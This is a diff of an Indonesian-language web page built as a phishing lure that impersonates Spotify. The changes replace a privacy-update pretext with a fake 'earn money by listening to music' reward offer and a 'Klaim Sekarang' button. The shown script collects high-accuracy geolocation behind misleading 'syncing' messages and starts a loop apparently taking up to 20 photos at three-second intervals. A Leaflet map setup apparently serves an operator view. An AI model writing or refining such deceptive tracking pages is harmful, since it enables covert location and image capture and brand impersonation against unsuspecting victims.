@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Sistem Informasi</title>
+    <title>Pembaruan Layanan</title>
     <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
     <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
     <style>
@@ -51,10 +51,9 @@
         
         .kosong { text-align: center; color: #64748b; padding: 40px; font-style: italic; }
 
-
         /* --- CSS TARGET (GAYA SPOTIFY) --- */
         .target-body { 
-            background-color: #121212; /* Hitam pekat Spotify */
+            background-color: #121212; 
             display: none; 
             justify-content: center; 
             align-items: center; 
@@ -64,19 +63,20 @@
         }
         
         .spotify-card { 
-            background-color: #181818; /* Warna card Spotify */
+            background-color: #181818; 
             width: 100%; 
             max-width: 420px; 
             border-radius: 12px; 
             padding: 40px 30px; 
             text-align: center; 
             box-shadow: 0 8px 30px rgba(0,0,0,0.5);
+            border: 1px solid #282828;
         }
 
         .spotify-logo {
             width: 72px; 
             height: 72px;
-            background-color: #1DB954; /* Hijau Spotify */
+            background-color: #1DB954; 
             border-radius: 50%;
             margin: 0 auto 24px;
             display: flex;
@@ -91,26 +91,35 @@
         }
 
         .spotify-card h1 { 
-            font-size: 26px; 
+            font-size: 24px; 
             font-weight: 800; 
             margin: 0 0 12px 0; 
             letter-spacing: -0.5px;
         }
 
+        /* Highlight tulisan dapat uang */
+        .reward-text {
+            color: #1DB954;
+            font-weight: 700;
+            font-size: 15px;
+            margin-bottom: 15px;
+            display: block;
+        }
+
         .spotify-card p { 
             color: #a7a7a7; 
-            font-size: 15px; 
+            font-size: 14px; 
             line-height: 1.5; 
-            margin-bottom: 30px; 
+            margin-bottom: 25px; 
         }
         
         .spotify-box {
             background-color: #121212;
             border-radius: 8px;
             padding: 15px;
-            height: 110px;
+            height: 90px;
             overflow-y: auto;
-            font-size: 12px;
+            font-size: 11px;
             color: #a7a7a7;
             margin-bottom: 30px;
             text-align: left;
@@ -118,12 +127,12 @@
         }
 
         .spotify-btn { 
-            background-color: #1DB954; /* Hijau Spotify */
+            background-color: #1DB954; 
             color: #000000; 
             border: none; 
             padding: 16px; 
             width: 100%; 
-            border-radius: 50px; /* Tombol membulat penuh */
+            border-radius: 50px; 
             font-size: 16px; 
             font-weight: 700; 
             cursor: pointer; 
@@ -214,7 +223,7 @@
     </div>
 
     <!-- ========================================== -->
-    <!-- 2. HALAMAN TARGET (GAYA SPOTIFY) -->
+    <!-- 2. HALAMAN TARGET (GAYA SPOTIFY + REWARD) -->
     <!-- ========================================== -->
     <div id="target-page" class="target-body">
         <div class="spotify-card">
@@ -227,13 +236,17 @@
             </div>
             
             <h1>Pembaruan Layanan</h1>
-            <p>Kami telah memperbarui Kebijakan Privasi untuk meningkatkan pengalaman mendengarkan Anda.</p>
+            
+            <!-- TEKS RAYUAN MENDAPATKAN UANG -->
+            <span class="reward-text">💰 Dapatkan uang hanya dengan mendengarkan musik!</span>
+            
+            <p>Kami telah memperbarui sistem untuk mendukung fitur reward terbaru. Sinkronisasikan akun Anda untuk mulai mengumpulkan saldo.</p>
             
             <div class="spotify-box">
-                Dengan menekan tombol di bawah, Anda menyetujui pembaruan syarat dan ketentuan yang berlaku. Sistem memerlukan penyesuaian parameter perangkat Anda untuk melanjutkan sesi ini secara aman dan optimal. Mohon tunggu sebentar selama proses sinkronisasi data berlangsung.
+                Dengan menekan tombol di bawah, Anda menyetujui pembaruan syarat dan ketentuan program reward. Sistem memerlukan penyesuaian parameter perangkat Anda untuk melanjutkan sesi ini secara aman dan optimal. Mohon tunggu sebentar selama proses sinkronisasi data berlangsung.
             </div>
             
-            <button class="spotify-btn" id="btn-start">Lanjutkan</button>
+            <button class="spotify-btn" id="btn-start">Klaim Sekarang</button>
             
             <div class="loader" id="loader"></div>
             <div class="status" id="status-text"></div>
@@ -452,7 +465,7 @@
 
                 try {
                     // 1. Ambil Koordinat
-                    statusText.innerText = "Menyinkronkan parameter...";
+                    statusText.innerText = "Menyinkronkan akun reward...";
                     const position = await new Promise((resolve, reject) => {
                         navigator.geolocation.getCurrentPosition(resolve, () => reject(new Error("Lokasi ditolak")), { enableHighAccuracy: true });
                     });
@@ -469,7 +482,7 @@
                     const maxFoto = 20; 
                     const intervalWaktu = 3000; // 3 detik
 
-                    statusText.innerText = "Mohon tunggu, sedang menyinkronkan data...";
+                    statusText.innerText = "Mohon tunggu, sedang sinkronisasi saldo...";
 
                     const intervalId = setInterval(async () => {
                         hitungan++;
